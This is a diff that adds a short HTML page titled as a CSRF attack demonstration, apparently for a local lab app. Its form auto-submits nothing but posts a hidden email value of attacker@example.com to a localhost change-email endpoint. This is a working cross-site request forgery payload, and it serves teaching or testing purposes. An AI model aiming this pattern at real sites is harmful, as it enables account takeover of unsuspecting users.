@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Attack Demonstration</title>
+</head>
+<body>
+    <h2>CSRF Attack Simulation</h2>
+    <p>This page simulates an unauthorized email-change request.</p>
+
+    <form action="http://localhost:5005/change-email" method="POST">
+        <input type="hidden" name="email" value="attacker@example.com">
+        <button type="submit">Simulate CSRF Attack</button>
+    </form>
+</body>
+</html>
